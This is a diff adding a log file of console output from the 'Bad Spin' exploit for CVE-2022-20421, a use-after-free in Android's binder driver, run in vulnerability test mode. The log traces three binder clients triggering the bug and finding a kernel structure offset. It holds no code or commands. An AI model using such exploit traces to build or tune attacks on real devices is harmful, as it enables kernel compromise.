@@ -1,0 +1,48 @@
+==========================================
+Bad Spin Exploit (CVE-2022-20421) by 0xkol
+==========================================
+[x] Vulnerability test mode
+[x] Trigger vulnerability... (mode = 1)
+[32624:32624] New binder client: C
+C: lookup A => handle = 2
+C: Wait for A...
+[x] Trigger use-after-free
+==========================================
+Bad Spin Exploit (CVE-2022-20421) by 0xkol
+==========================================
+[x] Vulnerability test mode
+[x] Trigger vulnerability... (mode = 1)
+[32622:32622] New binder client: A
+A: lookup B => handle = 2
+A: Waiting for strong nodes...
+A: 1 references accepted
+A: Sending 1 strong handles to B
+Txn size: 1023.562500KB
+A: Done sending transaction. BR_FAILED_REPLY
+monitor_thread_a: Waiting for death notification
+monitor_thread_a: Found dead binder (cookie = 0x5858585858585858)
+monitor_thread_a: Done
+poc_a_wait_for_c_death: Waiting for C death notification
+poc_a_wait_for_c_death: Found dead binder (cookie = 0x6161616161616161)
+[x] Finish spinning at spin_lock()
+==========================================
+Bad Spin Exploit (CVE-2022-20421) by 0xkol
+==========================================
+[x] Vulnerability test mode
+[x] Trigger vulnerability... (mode = 1)
+[32623:32623] New binder client: B
+B: Searching for magic badcab1ebadcab1e....
+B: Destroying
+B: Finish. 
+	Freeing ptmx...
+	Joining blocker threads...
+	All blocker threads joined.
+offsetof(inner_lock, binder_proc) = -3
+==========================================
+Bad Spin Exploit (CVE-2022-20421) by 0xkol
+==========================================
+[x] Vulnerability test mode
+[x] Trigger vulnerability... (mode = 1)
+TEST: 0/1
+[x] Found binder_proc's inner_lock offset: -3 (vuln_fd 0)
+
